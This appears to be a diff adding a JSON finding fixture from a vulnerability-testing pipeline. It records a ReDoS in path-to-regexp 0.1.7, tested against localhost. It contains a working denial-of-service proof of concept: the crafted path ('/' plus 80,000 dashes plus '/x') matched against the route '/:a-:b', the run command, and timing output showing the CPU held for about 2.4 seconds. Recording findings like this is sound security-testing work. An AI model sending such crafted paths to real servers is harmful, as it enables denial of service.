@@ -1,0 +1,17 @@
+{
+  "id": "owasp-011-finding",
+  "title": "ReDoS in path-to-regexp (component fixture)",
+  "vuln_class": "other",
+  "target": "localhost",
+  "component": "CLI app.js: path-to-regexp route matching",
+  "severity": "medium",
+  "verdict": "confirmed",
+  "poc": {
+    "reproduction_vector": "cd <build> && ATTACK_N=80000 node app.js (matches the path '/' + '-' x 80000 + '/x' against the route \"/:a-:b\")",
+    "observed_side_effect": "ReDoS CONFIRMED: one crafted path held the CPU for 2383 ms (benign path: 0 ms).",
+    "tool": "single-target PoC via GuardedRunner",
+    "raw_evidence": "-- Benign path '/london-paris':\nversion=0.1.7 route=\"/:a-:b\" regex=/^\\/(?:([^\\/]+?))-(?:([^\\/]+?))\\/?$/i\ninputLen=13 match=true elapsed_ms=0.0\n-- Malicious path '/' + '-'x80000 + '/x':\nversion=0.1.7 route=\"/:a-:b\" regex=/^\\/(?:([^\\/]+?))-(?:([^\\/]+?))\\/?$/i\ninputLen=80003 match=false elapsed_ms=2382.5\n>>> ReDoS CONFIRMED: one crafted path held the CPU for 2383 ms (benign path: 0 ms)."
+  },
+  "judge_reasoning": null,
+  "created_at": "2026-11-24T00:00:00Z"
+}
